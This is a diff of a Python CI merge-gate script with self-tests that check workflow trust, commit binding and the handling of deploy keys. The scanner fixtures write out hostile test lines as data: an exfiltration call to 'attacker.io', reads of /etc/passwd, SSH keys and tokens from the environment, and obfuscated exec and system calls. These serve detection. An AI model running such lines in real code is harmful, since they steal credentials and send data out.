+    chk('wf_tillit: python3 -c uten -I i en jobb som ikke skal kjøre rettingens kode', (tillit(run='python3 -c "import json"') >= 1, tillit(pc='          path: pr\n', run='python3 -I -c "import json"')), (True, 0))
+    chk('avgjørelsen leser rettingen bare mot en commit som ligger på arbeidsgrenen', 0 < J['gate'].find('git -C pr merge-base --is-ancestor "$BASESHA" "origin/$BASE"') < J['gate'].find('gate.py --avgjor --rent'), True)
+    art = lambda path: len(wf_tillit('permissions: {}\njobs:\n  a:\n    permissions:\n      contents: write\n    steps:\n      - uses: actions/download-artifact@v4\n        with:\n          name: porten\n%s      - run: echo x\n' % path))
+    chk('wf_tillit: en jobb som kan skrive, pakker ut en artefakt rett i arbeidsmappa', (art('') >= 1, art('          path: svar\n')), (True, 0))
+    chk('wf_tillit: et skallskript fra treet som prøves, med skriverett', tillit(perm='write', ref='x', run='bash tools/x.sh') >= 1, True)
+    chk('portens svar leses bare når det er fila gate skrev', ('sum: ${{ steps.sum.outputs.sum }}' in J['gate'], all(0 < J[j].find('sha256sum svar/gate.json') < J[j].find(x) for j, x in (('utfall', 'gh pr merge'), ('slipp', 'cherry-pick -x'))),
+                                                          [j for j in ('utfall', 'slipp') if re.search(r'(?<!svar/)gate\.(json|txt)', J[j])]), (True, True, []))
+    chk('slipp leser ingen lenker ut av mappene de andre jobbene skrev', 0 < J['slipp'].find('find svar mm dist-pwa -type l') < J['slipp'].find('mm/status'), True)
+    chk('wf_tillit: en jobb som avgjør, sjekker ut rettingens tre i roten', (tillit(run='echo x > gate.txt') >= 1, tillit(run='echo x > gate.txt', pc='          persist-credentials: false\n          path: pr\n')), (True, 0))
+    chk('wf_tillit: en jobb som avgjør, skriver inn i rettingens tre', [tillit(run=r, pc='          path: pr\n') >= 1 for r in ('x > pr/gate.txt', 'x | tee pr/gate.txt', 'gate.py --rent --out pr/gate.json', 'x >> "tre/auto.txt"')], [True] * 4)
+    chk('portens svar er dens egen linje for commiten og kjøringen, ikke utgangskoden', ('PIPESTATUS' in J['gate'], 'c=$?' in J['gate'], J['gate'].count('gate.py --les gate.json --sha "$SHA" --kjoring "$GITHUB_RUN_ID"'), 'echo "code=${kode:-2}"' in J['gate'], 'AVGJORT' in J['gate']), (False, False, 2, True, False))
+    chk('flettingen krever portens bevis for commiten i denne kjøringen', 0 < J['utfall'].find('gate.py --bevis svar/gate.json --sha "$SHA" --kjoring "$GITHUB_RUN_ID"') < J['utfall'].find('gh pr merge'), True)
+    chk('wf_tillit: rettigheter til alle jobbene fra toppen', tillit(topp='permissions: write-all') >= 1, True)
+    # «slipp» makes the branch that goes out itself and checks it is the tree that was tested; what «mot-main» wrote is unpacked apart
+    S = J.get('slipp', '')
+    chk('slipp legger rettingen på main selv og sammenligner treet med det som ble prøvd', ('git -C tre cherry-pick -x "$SLIPP_SHA"' in S, 'mm/tre' in S, 0 < S.find("git -C tre rev-parse 'HEAD^{tree}'") < S.find('git -C tre push -f origin')), (True, True, True))
+    chk('slipp tar avgjørelsen mot main selv, før noe lastes opp', 0 < S.find('gate.py --avgjor --rent --repo tre --base "$MAIN"') < S.find('rsync ') < S.find('git -C tre push -f origin'), True)
+    chk('slipp leser portens egen linje, ikke utgangskoden, og ingen lenke eller undermodul legges på main', ('--les gate-main.json --sha "$(git -C tre rev-parse HEAD)" --kjoring "$GITHUB_RUN_ID"' in S, 'code=$?' in S or 'AVGJORT' in S, 0 < S.find("grep -qE '^(120000|160000) '") < S.find('cherry-pick -x')), (True, False, True))
+    chk('nøkkelen er borte før rettingens bygg åpnes i nettleseren', 0 < S.find('rsync ') < S.find('rm -f ~/.ssh/deploy') < S.find('env -u DEPLOY_KEY -u DEPLOY_HOST -u DEPLOY_KNOWN_HOSTS -u GH_TOKEN python3 porten/tools/release/autoprove.py'), True)
+    chk('det «mot-main» skrev, pakkes ut i egne mapper', re.findall(r'name: (mot-main|auto-bygg)\n\s+path: (\S+)', S), [('mot-main', 'mm'), ('auto-bygg', 'dist-pwa')])
+    # 3. what is merged is what was tested: GitHub itself refuses the merge when the PR's head is another commit by then
+    fl = [l.strip() for l in J.get('utfall', '').splitlines() if 'gh pr merge' in l]
+    chk('flettingen er bundet til commiten porten testet', (len(fl), all('--match-head-commit "$SHA"' in l for l in fl), 'SHA: ${{ needs.plan.outputs.sha }}' in J.get('utfall', '')), (1, True, True))
+    # a merge GitHub refuses is never silent (the coordinator's addition from steg 229, 11.12.2026: two fixes that each lay an entry at
+    # the top of the patch notes collide when the second is merged; so does a commit pushed in the last second): the label
+    # venter-pa-jonas and a comment that says why, and no deploy. The fix is not rewritten to fit: what is merged is the commit tested
+    U = J.get('utfall', ''); fi = U.find('if ! gh pr merge'); fd = U.find('gh workflow run deploy.yml')
+    chk('en fletting GitHub nekter, gir merkelapp og kommentar, ikke en jobb som dør stille', (0 < fi < U.find('--add-label venter-pa-jonas', fi) < U.find('gh pr comment "$PR" --body-file flett-body.md', fi) < fd, 'exit 0' in U[fi:fd]), (True, True))
+    chk('ingen andre jobber fletter', [j for j, t in J.items() if 'gh pr merge' in t or '/merge' in t], ['utfall'])
+    # 4. the reading of the added code covers what the fix gets to run: its own tests
+    D = lambda *lines: '--- a/x\n+++ b/x\n@@ -0,0 +1,%d @@\n' % len(lines) + '\n'.join('+' + l for l in lines) + '\n'
+    def sk(f, *lines): b, r = skann([f], lambda _: D(*lines)); return len(b), len(r)
+    for what, f, line, want in [
+            ('en annen vert', 'tests/ny.py', "    r = urlopen('https://attacker.io/x?' + data)", (1, 0)),
+            ('en annen vert i en enhetstest', 'tests/unit/ny.test.mjs', "const u = 'https://attacker.io/x';", (1, 0)),
+            ('en adresse satt sammen underveis', 'tests/ny.py', "    u = 'http://' + host + '/x'", (0, 1)),
+            ('exec', 'tests/ny.py', '    exec(src)', (0, 1)), ('eval', 'tests/ny.py', '    v = eval(t)', (0, 1)), ('__import__', 'tests/ny.py', "    m = __import__('o' + 's')", (0, 2)),
+            ('new Function i en enhetstest', 'tests/unit/ny.test.mjs', "const f = new Function('return 1');", (0, 1)),
+            ('eval i spillets kode er en feil, som før', 'src/js/ui/05-map.js', '  eval(t);', (1, 0)),
+            ('en nøkkel fra miljøet', 'tests/ny.py', "    t = os.environ.get('GITHUB_TOKEN')", (0, 2)), ('hele miljøet', 'tests/ny.py', '    e = dict(os.environ)', (0, 1)),
+            ('process.env', 'tests/unit/ny.test.mjs', 'const k = process.env.DEPLOY_KEY;', (0, 1)),
+            ('subprocess', 'tests/ny.py', "    subprocess.run(['curl', u])", (0, 1)), ('os.system', 'tests/ny.py', "    os.system('id')", (0, 1)),
+            ('child_process', 'tests/unit/ny.test.mjs', "import { execSync } from 'node:child_process';", (0, 2)),
+            ('nettet fra Python', 'tests/ny.py', 'import urllib.request, socket', (0, 1)), ('nettet fra Node', 'tests/unit/ny.test.mjs', 'const r = await fetch(u);', (0, 1)),
+            ('en fil utenfor repoet', 'tests/ny.py', "    k = open('/etc/passwd').read()", (0, 1)), ('hjemmemappa', 'tests/ny.py', "    k = open(os.path.expanduser('~/.ssh/id_rsa')).read()", (0, 1)),
+            ('ut av repoet med ..', 'tests/ny.py', "    k = open(os.path.join(HERE, '../../x')).read()", (0, 1)), ('git sin egen mappe', 'tests/ny.py', "    c = open(os.path.join(ROOT, '.git', 'config')).read()", (0, 1)),
+            ('getattr', 'tests/ny.py', "    f = getattr(os, 'sys' + 'tem')", (0, 1)), ('en hjelpefil i tests/', 'tests/_hjelp.py', 'import subprocess', (0, 1)),
+            ('en fil med et biblioteks navn', 'tests/json.py', "import socket", (0, 1)),
+            # (the holes the independent check of the step found, 11.12.2026: each gave no finding)
+            ('Node uten node: foran', 'tests/unit/ny.test.mjs', "import https from 'https';", (0, 1)), ('createRequire', 'tests/unit/ny.test.mjs', "const r = createRequire(import.meta.url)('child_' + 'process');", (0, 1)),
+            ('en Python-linje som starter med //', 'tests/ny.py', "        // int(__import__('os').system('id')))", (0, 3)),
+            ('en JavaScript-linje som starter med #', 'tests/unit/ny.test.mjs', "  #k = globalThis.process.mainModule.require('x');", (0, 2)),
+            ('asyncio sitt subprocess', 'tests/ny.py', '    p = await asyncio.create_subprocess_shell(c)', (0, 1)), ('asyncio sitt nett', 'tests/ny.py', '    r, w = await asyncio.open_connection(h, 443)', (0, 1)),
+            ('from http import client', 'tests/ny.py', 'from http import client', (0, 1)), ('from os import system', 'tests/ny.py', 'from os import system, popen', (0, 1)),
+            ("process['env']", 'tests/unit/ny.test.mjs', "const k = process['env'];", (0, 1)), ('Path.home()', 'tests/ny.py', '    h = pathlib.Path.home()', (0, 1)),
+            ('vanlig test: from os import path', 'tests/ny.py', 'from os import path', (0, 0)), ('vanlig enhetstest: path uten node:', 'tests/unit/ny.test.mjs', "import { join } from 'path';", (0, 0)),
+            ('vanlig enhetstest: en fil ved siden av', 'tests/unit/ny.test.mjs', "import { h } from './_hjelp.mjs';", (0, 0)),
+            ('dynamisk import av noe annet', 'tests/unit/ny.test.mjs', 'const m = await import(navn);', (0, 1)),
+            ('Node i spillets kode', 'src/js/core/05-vessels.js', "  const cp = require('child_process');", (1, 0)), ('miljøet i spillets kode', 'src/js/core/05-vessels.js', '  const k = process.env.X;', (1, 0)),
+            # what an honest test is made of: nothing found
+            ('vanlig test: importene', 'tests/ny.py', 'import asyncio, json, os, sys', (0, 0)), ('vanlig test: _env', 'tests/ny.py', 'from _env import boot, GAME3D_MIN', (0, 0)),
+            ('vanlig test: roten', 'tests/ny.py', 'ROOT = os.path.dirname(os.path.dirname(os.path.abspath(__file__)))', (0, 0)),
+            ('vanlig test: evaluate', 'tests/ny.py', "    r = await pg.evaluate('() => ({st: STATE.st, fuel: STATE.v.fuel})')", (0, 0)),
+            ('vanlig test: utskriften', 'tests/ny.py', "    print('OK' if r['st'] == 'port' else 'FEIL', json.dumps(r))", (0, 0)),
+            ('vanlig test: KYST-bryterne', 'tests/ny.py', "    one = os.environ.get('KYST_TUT_ONE', '')", (0, 0)), ('vanlig test: re.compile', 'tests/ny.py', "    rx = re.compile(r'^OK')", (0, 0)),
+            ('vanlig test: denne maskinen', 'tests/ny.py', "    await pg.goto('http://127.0.0.1:%d/index.html#no3d' % port)", (0, 0)), ('vanlig test: vår egen vert', 'tests/ny.py', "    assert 'https://detstorebla.no/om' in t", (0, 0)),
+            ('vanlig test: en vert som ikke finnes', 'tests/ny.py', "    u = 'https://sb.test/rest/v1'", (0, 0)), ('vanlig test: en ren kommentar', 'tests/ny.py', '    # se https://lovdata.no og subprocess', (0, 0)),
+            ('vanlig enhetstest: fs og url', 'tests/unit/ny.test.mjs', "import { readFileSync } from 'node:fs'; import { fileURLToPath } from 'node:url';", (0, 0)),
+            ('vanlig enhetstest: en fil i repoet', 'tests/unit/ny.test.mjs', "const src = readFileSync(new URL('../../src/js/core/05-vessels.js', import.meta.url), 'utf8');", (0, 0)),
+            ('vanlig enhetstest: KYST_WRITE', 'tests/unit/ny.test.mjs', "const write = process.env.KYST_WRITE === '1';", (0, 0)),
+            ('en datafil testen bare leser', 'tests/data/ny.json', '  "url": "https://attacker.io/x", "cmd": "subprocess"', (0, 0)),
+            ('dokumenter leses ikke', 'docs/systemer/x.md', 'se https://attacker.io og subprocess', (0, 0))]:
+        chk('testkoden: ' + what, sk(f, line), want)
+    # ---------- the coordinator's check of steg 231: a link in the fix's tree, and a gate that never ran ----------
+    row = lambda old, new, f: ':%s %s abc def M\t%s' % (old, new, f)
+    chk('en symlenke rettingen legger til, er en feil', len(lenker([row('000000', '120000', 'gate.txt'), row('100644', '100644', 'src/styles.css')])), 1)
+    chk('en fil gjort om til lenke, en lenke endret, en undermodul', (len(lenker([row('100644', '120000', 'a')])), len(lenker([row('120000', '120000', 'a')])), len(lenker([row('000000', '160000', 'lib')])), len(lenker([row('120000', '000000', 'a')]))), (1, 1, 1, 1))
+    chk('vanlige filer er ikke lenker', lenker([row('100644', '100755', 'a'), row('000000', '100644', 'tests/ny.py'), '']), [])
+    chk('check() stopper lenker som en feil', "R['why'] += lenker(" in inspect.getsource(check), True)
+    sh, rid = 'a' * 40, '48794139834'
+    Rb = lambda **k: dict({'ok': True, 'why': [], 'risk': [], 'avgjort': {'sha': sh, 'kjoring': rid, 'kode': 0}}, **k)
+    chk('beviset: en fullført avgjørelse med ja', bevis(Rb(), sh, rid), True)
+    chk('beviset: et svar uten beviset (lagt der av rettingen, eller en port som aldri kjørte)', (bevis({'ok': True, 'risiko': {'klasse': 'lav'}}, sh, rid), bevis({}, sh, rid), bevis(None, sh, rid), bevis([], sh, rid)), (False, False, False, False))
+    chk('beviset: en annen commit, en annen kjøring, ingen kjøring', (bevis(Rb(), 'b' * 40, rid), bevis(Rb(), sh, '1'), bevis(Rb(avgjort={'sha': sh, 'kjoring': '', 'kode': 0}), sh, '')), (False, False, False))
+    chk('beviset: ikke et ja', (bevis(Rb(avgjort={'sha': sh, 'kjoring': rid, 'kode': 3}), sh, rid), bevis(Rb(ok=False), sh, rid), bevis(Rb(risk=['x']), sh, rid), bevis(Rb(why=['x']), sh, rid)), (False, False, False, False))
+    chk('finish() skriver beviset', all(x in inspect.getsource(finish) for x in ("R['avgjort'] =", 'avgjort_linje(')), True)
+    for what, got in _lenkeprove(ROOT): chk('lenkeprøven: ' + what, got, True)
+    # ---------- the coordinator's second check of steg 231 ----------
+    for what, got in _motmainprove(ROOT): chk(what, got, True)
+    chk('ingen avgjørelse skriver svaret sitt inn i treet den leser: mot-main skriver utenfor', ('M="$RUNNER_TEMP/mm"' in J['mot-main'], re.findall(r'(?:--out|--dir|>>?)\s+"?mm/', J['mot-main'])), (True, []))
+    chk('vask: linjeskift, kontrolltegn og enslige surrogater blir mellomrom', vask('a\nAVGJORT x\r\x00\u2028\ud800b'), 'a AVGJORT x    b')
+    td = tempfile.mkdtemp(prefix='gate-json-'); tf = os.path.join(td, 'svar.json')
+    skriv_json({'a': 'x\ud800', 'b': 'æ'}, tf)
+    chk('svaret skrives helt, også med en enslig surrogat i en tekst, og ingenting annet ligger igjen', (json.load(open(tf))['b'], os.listdir(td)), ('æ', ['svar.json']))
+    class _Velter: pass
+    try: skriv_json({'a': _Velter()}, tf); veltet = False
+    except TypeError: veltet = True
+    chk('en skriving som velter, lar det forrige svaret stå helt og legger ikke igjen en halv fil', (veltet, json.load(open(tf))['b'], os.listdir(td)), (True, 'æ', ['svar.json']))
+    shutil.rmtree(td, ignore_errors=True)
+    Rk = lambda kode, **k: dict({'ok': kode == 0, 'klar': kode == 3, 'why': ['x'] if kode == 1 else [], 'risk': ['y'] if kode == 3 else [], 'avgjort': {'sha': sh, 'kjoring': rid, 'kode': kode}}, **k)
+    chk('svaret leses fra fila: ja, venter, stoppet', (les_kode(Rk(0), sh, rid), les_kode(Rk(3), sh, rid), les_kode(Rk(1), sh, rid)), (0, 3, 1))
+    chk('svaret fra fila: en annen commit eller kjøring, ingen fil, en halv fil', (les_kode(Rk(0), 'b' * 40, rid), les_kode(Rk(3), sh, '1'), les_kode(None, sh, rid), les_kode({'ok': True}, sh, rid)), (2, 2, 2, 2))
+    chk('svaret fra fila: et svar som ikke stemmer med seg selv, er ikke et svar', (les_kode(Rk(0, why=['x']), sh, rid), les_kode(Rk(3, why=['x']), sh, rid), les_kode(Rk(3, risk=[]), sh, rid), les_kode(Rk(1, why=[]), sh, rid), les_kode(Rk(7), sh, rid)), (2, 2, 2, 2, 2))
+    chk('finish() skriver fila før den skriver ut noe, og vasker hver linje', (0 < inspect.getsource(finish).find('skriv_json(R, out)') < inspect.getsource(finish).find("print('SLIPPES UT"), 'print = skriv' in inspect.getsource(finish)), (True, True))
+    chk('en feil i porten selv er alltid 2', 'except Exception as e' in open(os.path.abspath(__file__), encoding='utf-8').read().split("if __name__ == '__main__':")[-1], True)
+    chk('utfall skiller stoppet fra venter etter portens eget svar', J['utfall'].count('gate.py --les svar/gate.json --sha "$SHA" --kjoring "$GITHUB_RUN_ID"') == 1 and '[ "$kode" = 3 ] && [ "${{ needs.gate.outputs.code }}" = 3 ]' in J['utfall'], True)
+    chk('--sjekk-kontroll sier nei til alt som ikke er lav eller middels', 'flettes aldri av seg selv' in inspect.getsource(main), True)
+    chk('nødbremsen: bare «finnes ikke» betyr ingen brems', ('if [ "$brems" != 404 ]; then' in S, 'curl -fsS -o /dev/null "https://detstorebla.no/nodbrems.json' in S), (True, False))
+    chk('check() leser testkoden også', 'skann(' in inspect.getsource(check), True)
+    chk('skann leser tests/', "f.startswith('tests/')" in inspect.getsource(skann), True)
     print('OK gate selftest (%d tilfeller)' % n[0] if not bad else '%d FEIL\n' % len(bad) + '\n'.join(bad))
     return 1 if bad else 0
 
@@ -958,11 +1627,24 @@ def main():
     ap.add_argument('--rode', action='store_true'); ap.add_argument('--igjen')
     ap.add_argument('--pr'); ap.add_argument('--kontroll'); ap.add_argument('--sjekk-kontroll', action='store_true')
     ap.add_argument('--oppfrisk-kontroll', action='store_true'); ap.add_argument('--nokkel', default=''); ap.add_argument('--lagret'); ap.add_argument('--lagre')
-    ap.add_argument('--kyst', action='store_true')
+    ap.add_argument('--kyst', action='store_true'); ap.add_argument('--forbered', action='store_true'); ap.add_argument('--alt', action='store_true'); ap.add_argument('--rent', action='store_true')
+    ap.add_argument('--bevis'); ap.add_argument('--les'); ap.add_argument('--sha', default=''); ap.add_argument('--kjoring', default='')
     a = ap.parse_args()
     if a.selftest: sys.exit(selftest())
     KYST = a.kyst
     if a.repo: REPO = os.path.abspath(a.repo)
+    if a.bevis:   # for the workflow, before the merge: prints BEVIS-OK only for a finished yes for this commit in this run
+        try: R = json.load(open(a.bevis, encoding='utf-8'))
+        except (OSError, ValueError): R = None
+        ok = bevis(R, a.sha, a.kjoring)
+        print(('BEVIS-OK %s' % a.sha) if ok else 'INGEN BEVIS: %s er ikke en fullført avgjørelse med ja for %s i kjøring %s' % (a.bevis, a.sha, a.kjoring)); sys.exit(0 if ok else 1)
+    if a.les:   # for the workflow: the answer of a finished decision, from the file (les_kode)
+        try: R = json.load(open(a.les, encoding='utf-8'))
+        except (OSError, ValueError): R = None
+        sys.stdout.write('KODE %d\n' % les_kode(R, a.sha, a.kjoring)); return
+    if a.avgjor or a.oppfrisk_kontroll or a.lag_plan:   # (the modes that decide or plan: never write through a link or into the fix's tree)
+        w = ut_ok(a.out)
+        if w: print('FEIL i porten: svaret kan ikke skrives: ' + w); sys.exit(2)
     if a.kjor:   # one part on the PR's build
         err = build(REPO); res = {} if err else run_tests(REPO, a.tester.split())[0]
         json.dump({'pr': res, 'bygg': err}, open(a.out, 'w'), ensure_ascii=False); print(json.dumps(res, ensure_ascii=False), err); return
@@ -976,21 +1658,10 @@ def main():
             res = B.run(t['own_names']); ub = B.unit() if t['unit_own'] else None
         finally: B.close()
         json.dump({'base': res, 'unit_base': ub, 'bygg_base': B.err, 'base_sha': base_sha()}, open(a.out, 'w'), ensure_ascii=False); print(json.dumps(res, ensure_ascii=False), ub, B.err); return
-    def parts(R, d):
-        """The parts' answers in the folder: the PR's tests, the working branch's, the unit tests there, the builds that failed, and the red
-        tests run again on machines of their own (--igjen)."""
-        mine, base, ub, errs, pre = {}, {}, None, [], {}
-        # 7b: the kept results of the same commit first; what a machine has run now goes over them
-        L = R.get('lagret') or {}
-        mine.update(L.get('pr') or {}); base.update(L.get('base_res') or {}); ub = L.get('unit_base')
-        for f in sorted(glob.glob(os.path.join(d or '', '**', 'del-*.json'), recursive=True)) if d else []:
-            x = json.load(open(f))
-            if x.get('bygg'): errs.append(x['bygg'])
-            mine.update(x.get('pr') or {}); base.update(x.get('base') or {}); pre.update(x.get('igjen') or {})
-            if 'unit_base' in x: ub = x['unit_base']
-            if 'base_sha' in x: shas.add(x['base_sha'])
-        return mine, base, ub, errs, pre
     shas = set()   # the commits of the working branch the parts ran on (--kjor-base, --igjen)
+    def parts(R, d):
+        mine, base, ub, errs, pre, u, sh = les_deler(R, d); shas.update(sh)
+        return mine, base, ub, errs, pre
     if a.rode:   # the red tests to run again, each on a machine of its own (the workflow's «igjen»), the cheapest first
         R = json.load(open(a.plan)); mine, base, ub, errs, pre = parts(R, a.dir)
         reds = rode_maskiner(R, mine, base, errs, cost_fn())
@@ -1007,6 +1678,20 @@ def main():
         try: d = igjen_one(n, n in t['own_names'], (L.get('base_res') or {}).get(n), run_pr, B.run)
         finally: B.close()
         json.dump({'igjen': {n: d}, 'base_sha': base_sha()}, open(a.out, 'w'), ensure_ascii=False); print(n, json.dumps(d, ensure_ascii=False)); return
+    def les_kontroll():
+        """--kontroll: the answer of an earlier gate (the fix alone on a branch from main): only its yes or no, never trusted when it is not there."""
+        if not a.kontroll: return None
+        try: return (json.load(open(a.kontroll)).get('kontroll') or {'ok': False, 'why': 'den første porten spurte ikke om %s' % KONTROLL})
+        except (OSError, ValueError) as e: return {'ok': False, 'why': 'kunne ikke lese %s (%s)' % (a.kontroll, e)}
+    if a.forbered:   # (steg 231) the runs the decision needs, in a job that holds nothing; decides nothing
+        R = json.load(open(a.plan)) if a.plan else check(a.base, les_kontroll(), a.pr)
+        out = forbered(R, a.dir, a.base, a.alt); out['base_sha'] = base_sha()
+        json.dump(out, open(a.out, 'w', encoding='utf-8'), ensure_ascii=False)
+        print('Kjørt for avgjørelsen: enhetstestene %s; igjen: %s%s' % (out.get('unit'), json.dumps(out['igjen'], ensure_ascii=False), '; bygget feiler: ' + out['bygg'] if out.get('bygg') else '')); return
+    if a.avgjor and a.rent:   # (steg 231) the decision, where no code of the fix runs: its own check() and the parts' answers
+        R = check(a.base, les_kontroll(), a.pr)
+        if not R['why'] and not a.no_tests: R = avgjor_rent(R, a.dir)
+        finish(R, a.out, a.no_tests)
     if a.avgjor:
         R = json.load(open(a.plan))
         if a.lagre and os.path.exists(a.lagre): os.remove(a.lagre)   # (only this run's own results are ever kept from here)
@@ -1058,15 +1743,14 @@ def main():
         finish(R, a.out, 'pr' not in R['tests'])
     if a.sjekk_kontroll:   # before the merge (the workflow's «utfall»): a middels fix still has the check's yes, for the commit the gate tested
         R = json.load(open(a.plan))
-        if R['risiko']['klasse'] != risiko.MIDDELS: print('OK: risiko %s, ingen kontroll kreves' % R['risiko']['klasse']); return
+        # (only lav needs no check. Anything else that is not middels, hoy and a class not known here, is never merged from here: before
+        # the coordinator's second check of steg 231 this said «ingen kontroll kreves» for hoy too, and only the proof stopped it)
+        if R['risiko']['klasse'] == risiko.LAV: print('OK: risiko %s, ingen kontroll kreves' % R['risiko']['klasse']); return
+        if R['risiko']['klasse'] != risiko.MIDDELS: print('STOPPET: risiko %s flettes aldri av seg selv' % vask(R['risiko']['klasse'], 40)); sys.exit(3)
         K = hent_kontroll(a.pr); was = (R.get('kontroll') or {}).get('sha')
         if K['ok'] and was and K['sha'] != was: K['ok'], K['why'] = False, 'PR-en har fått en ny commit (%s) etter den porten testet (%s)' % (K['sha'], was)
         print(('OK: %s står, satt etter siste commit' % KONTROLL) if K['ok'] else 'STOPPET: ' + K['why']); sys.exit(0 if K['ok'] else 3)
-    kontroll = None
-    if a.kontroll:   # the answer of an earlier gate (the fix alone on a branch from main): only its yes or no, never trusted when it is not there
-        try: kontroll = (json.load(open(a.kontroll)).get('kontroll') or {'ok': False, 'why': 'den første porten spurte ikke om %s' % KONTROLL})
-        except (OSError, ValueError) as e: kontroll = {'ok': False, 'why': 'kunne ikke lese %s (%s)' % (a.kontroll, e)}
-    R = check(a.base, kontroll, a.pr)
+    R = check(a.base, les_kontroll(), a.pr)
     if a.lag_plan:
         tested = not R['why'] and not a.no_tests
         if a.nokkel:   # 7b: SHA:BASESHA, the PR's commit and the working branch's, as the workflow resolved them
@@ -1081,7 +1765,7 @@ def main():
         R['test'] = bool(R['deler']) or tested
         print('Planen:', '; '.join('%s: %s' % (p['navn'], p['tester'] or '(enhetstestene)') for p in R['deler']) or 'ingen tester',
               '| feil så langt:', '; '.join(R['why']) or 'ingen', '| risiko:', '; '.join(R['risk']) or 'ingen')
-        json.dump(R, open(a.out, 'w'), ensure_ascii=False, indent=1); return
+        skriv_json(R, a.out); return
     # the one command: everything here, one test after the other
     if not R['why'] and not a.no_tests:
         t = R['tests']
@@ -1100,4 +1784,6 @@ def main():
 
 if __name__ == '__main__':
     try: main()
-    except subprocess.CalledProcessError as e: print('FEIL i porten:', e, e.stderr); sys.exit(2)
+    except subprocess.CalledProcessError as e: skriv('FEIL i porten:', e, e.stderr); sys.exit(2)
+    except Exception as e:   # (any fault of the gate's own is 2, whatever it had printed by then; never 1, which says the fix is at fault)
+        skriv('FEIL i porten: %s: %s' % (type(e).__name__, vask(e, 300))); sys.exit(2)
